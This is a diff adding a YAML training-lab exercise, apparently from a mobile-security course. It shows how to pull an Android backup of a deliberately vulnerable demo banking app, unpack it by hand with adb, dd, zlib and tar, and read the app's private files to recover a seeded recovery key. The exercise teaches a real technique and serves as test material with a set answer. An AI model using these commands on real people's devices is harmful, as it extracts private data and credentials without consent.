@@ -1,0 +1,48 @@
+briefing: >
+  VaultBank sets `allowBackup="true"`, so its private sandbox can leave the phone
+  in an Android backup. Someone already ran `adb backup` against it and left the
+  archive in the device's Download folder. Pull it, unpack the Android backup
+  format by hand, and read the app's private notes to recover the account
+  recovery key.
+steps:
+  - title: Confirm the app allows backups
+    body: >
+      `dumpsys package` shows the installed app's flags. `ALLOW_BACKUP` means the
+      OS will hand its private files to a backup. That's the finding.
+    tool: terminal
+    cmd: adb shell dumpsys package org.masdojo.vaultbank | grep -m1 -E 'pkgFlags|flags='
+    check: {type: foreground, package: org.masdojo.vaultbank}
+  - title: Find the backup on the device
+    body: >
+      Shared storage (`/sdcard`) is readable over adb without root. Look in
+      `Download/` for a `.ab` file.
+    tool: terminal
+    cmd: adb shell ls -la /sdcard/Download/
+  - title: Pull it and look at the header
+    body: >
+      An Android backup starts with a short text header: magic, format
+      version, compressed flag, encryption (`none` here). Everything after
+      the header (24 bytes here) is a zlib stream.
+    tool: terminal
+    cmd: adb pull /sdcard/Download/vaultbank.ab . && xxd vaultbank.ab | head -3
+    check: {type: terminal, output: 'ANDROID BACKUP'}
+  - title: Strip the header, inflate, untar
+    body: >
+      Skip the 24-byte header, zlib-decompress the rest, and pipe the result
+      into `tar`. (`abe` does the same in one step; doing it by hand shows
+      what the format is.)
+    tool: terminal
+    cmd: >-
+      dd if=vaultbank.ab bs=24 skip=1 2>/dev/null | python3 -c "import sys,zlib; sys.stdout.buffer.write(zlib.decompress(sys.stdin.buffer.read()))" | tar xvf -
+  - title: Read the app's private files
+    body: >
+      The archive mirrors the sandbox: `apps/<pkg>/f/` = `files/`,
+      `sp/` = `shared_prefs/`, `db/` = `databases/`. Look through them for the
+      recovery key.
+    tool: terminal
+    cmd: find apps -type f && cat apps/org.masdojo.vaultbank/f/*
+    check: {type: terminal, answer: true}
+  - title: Submit the recovery key
+    body: >
+      Submit the recovery key you found. It's seeded for you.
+    check: {type: solved}
